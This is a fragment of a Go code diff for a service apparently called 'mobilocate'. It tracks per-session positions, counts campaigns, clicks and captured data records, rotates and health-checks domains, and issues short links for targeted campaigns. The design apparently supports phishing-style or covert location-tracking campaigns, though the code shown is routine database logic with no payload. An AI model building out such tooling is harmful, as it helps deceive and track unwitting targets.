+	data, err := s.redisClient.HGetAll(context.Background(), fmt.Sprintf("mobilocate:position:%s", sessionID)).Result()
+	if err != nil {
+		return nil, err
+	}
+
+	for k, v := range data {
+		result[k] = v
+	}
+	return result, nil
+}
+
+// AnalyticsService handles analytics queries
+type AnalyticsService struct {
+	ctx context.Context
+}
+
+func NewAnalyticsService() *AnalyticsService {
+	return &AnalyticsService{ctx: context.Background()}
+}
+
+func (s *AnalyticsService) GetDashboardStats(userID string) (map[string]interface{}, error) {
+	stats := make(map[string]interface{})
+
+	// Get campaign counts — if userID is empty, count all
+	var totalCampaigns, activeCampaigns int
+	var campaignQuery string
+	if userID == "" {
+		campaignQuery = "SELECT COUNT(*), COUNT(CASE WHEN status = 'active' THEN 1 END) FROM campaigns"
+	} else {
+		campaignQuery = "SELECT COUNT(*), COUNT(CASE WHEN status = 'active' THEN 1 END) FROM campaigns WHERE user_id = ?"
+	}
+	var queryArgs []interface{}
+	if userID != "" {
+		queryArgs = append(queryArgs, userID)
+	}
+
+	err := database.DB.QueryRow(campaignQuery, queryArgs...).Scan(&totalCampaigns, &activeCampaigns)
+	if err != nil {
+		return nil, err
+	}
+
+	// Get total clicks
+	var totalClicks int
+	var clicksQuery string
+	if userID == "" {
+		clicksQuery = "SELECT COALESCE(SUM(click_count), 0) FROM campaigns"
+	} else {
+		clicksQuery = "SELECT COALESCE(SUM(click_count), 0) FROM campaigns WHERE user_id = ?"
+	}
+	database.DB.QueryRow(clicksQuery, queryArgs...).Scan(&totalClicks)
+
+	// Get total data records
+	var totalData int
+	var dataQuery string
+	if userID == "" {
+		dataQuery = "SELECT COUNT(*) FROM data_records"
+	} else {
+		dataQuery = "SELECT COUNT(*) FROM data_records WHERE campaign_id IN (SELECT id FROM campaigns WHERE user_id = ?)"
+	}
+	database.DB.QueryRow(dataQuery, queryArgs...).Scan(&totalData)
+
+	stats["total_campaigns"] = totalCampaigns
+	stats["active_campaigns"] = activeCampaigns
+	stats["total_clicks"] = totalClicks
+	stats["total_data"] = totalData
+
+	return stats, nil
+}
+
+// Helper functions
+func stringToUUID(s string) uuid.UUID {
+	if s == "" {
+		return uuid.Nil
+	}
+	u, err := uuid.Parse(s)
+	if err != nil {
+		return uuid.Nil
+	}
+	return u
+}
+
+// DomainService handles domain rotation
+type DomainService struct {
+	cfg *config.Config
+	ctx context.Context
+}
+
+func NewDomainService() *DomainService {
+	return &DomainService{ctx: context.Background()}
+}
+
+func (s *DomainService) RotateDomains() ([]string, error) {
+	var domains []string
+	rows, err := database.DB.Query(
+		"SELECT domain FROM domains WHERE status = 'active' ORDER BY rotation_count ASC, created_at ASC")
+	if err != nil {
+		return nil, err
+	}
+	defer rows.Close()
+
+	for rows.Next() {
+		var domain string
+		if err := rows.Scan(&domain); err != nil {
+			continue
+		}
+		domains = append(domains, domain)
+	}
+	rows.Close()
+
+	// Bump the usage counter so the least-used domain is chosen next time.
+	if len(domains) > 0 {
+		if _, err := database.DB.Exec(
+			`UPDATE domains SET rotation_count = rotation_count + 1, updated_at = CURRENT_TIMESTAMP
+			 WHERE domain = ?`, domains[0]); err != nil {
+			log.Warn().Err(err).Str("domain", domains[0]).Msg("Failed to bump domain rotation counter")
+		}
+	}
+
+	return domains, nil
+}
+
+// HealthCheckDomain records a reachability probe result for a domain.
+func (s *DomainService) HealthCheckDomain(domain, status string) error {
+	_, err := database.DB.Exec(
+		`UPDATE domains SET health_checks = health_checks + 1, status = ?,
+		 last_health_check = CURRENT_TIMESTAMP, updated_at = CURRENT_TIMESTAMP
+		 WHERE domain = ?`, status, domain)
+	return err
+}
+
+// WorkflowService handles end-to-end campaign workflow
+type WorkflowService struct {
+	cfg *config.Config
+	ctx context.Context
+}
+
+func NewWorkflowService(cfg *config.Config) *WorkflowService {
+	return &WorkflowService{cfg: cfg, ctx: context.Background()}
+}
+
+func (s *WorkflowService) CreateCampaignWorkflow(targetID, templateID, name, link, userID string) (string, error) {
+	// Step 1: Create campaign
+	campaign, err := NewCampaignService(s.cfg).CreateCampaign(targetID, templateID, name, link, userID)
+	if err != nil {
+		return "", err
+	}
+
+	// Step 2: Generate short link
+	// Step 3: Queue notification
+	// Step 4: Return campaign details
+
+	return campaign.ShortLink, nil
+}
